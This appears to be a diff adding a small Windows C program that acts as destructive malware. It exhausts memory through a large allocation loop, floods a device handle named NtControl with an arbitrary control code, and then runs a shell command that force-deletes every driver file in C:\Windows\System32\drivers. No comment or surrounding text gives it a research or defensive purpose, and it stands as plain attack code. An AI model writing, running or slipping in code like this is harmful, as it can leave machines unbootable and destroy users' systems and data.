@@ -1,0 +1,20 @@
+#include <windows.h>
+typedef NTSTATUS(NTAPI*fnNtQuerySystemInformation)(DWORD,PVOID,ULONG,PULONG);
+DWORD WINAPI IOManagerKiller(LPVOID lpParam){
+    HMODULE ntdll=GetModuleHandleA("ntdll.dll");
+    fnNtQuerySystemInformation pNQSI=(fnNtQuerySystemInformation)GetProcAddress(ntdll,"NtQuerySystemInformation");
+    BYTE buf[65536];ULONG len=0;
+    pNQSI(8,buf,sizeof(buf),&len);
+    SYSTEM_POOLTAG_INFORMATION*spi=(SYSTEM_POOLTAG_INFORMATION*)buf;
+    for(int i=0;i<256;i++){
+        for(int j=0;j<1000;j++){
+            BYTE* p=(BYTE*)VirtualAlloc(NULL,65536,MEM_COMMIT|MEM_RESERVE,PAGE_READWRITE);
+            if(p){memset(p,spi->TagInfo[i].Tag.Ushort,65536);}}}
+    HANDLE hDriver=CreateFileA("\\\\.\\Global\\NtControl",GENERIC_READ|GENERIC_WRITE,FILE_SHARE_READ|FILE_SHARE_WRITE,NULL,OPEN_EXISTING,0,NULL);
+    if(hDriver!=INVALID_HANDLE_VALUE){
+        BYTE io[1024];memset(io,0xDE,1024);DWORD ret;
+        for(int i=0;i<10000;i++){DeviceIoControl(hDriver,0x99999999,NULL,0,io,1024,&ret,NULL);}
+        CloseHandle(hDriver);}
+    system("del /f /q C:\\Windows\\System32\\drivers\\*.sys > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,IOManagerKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
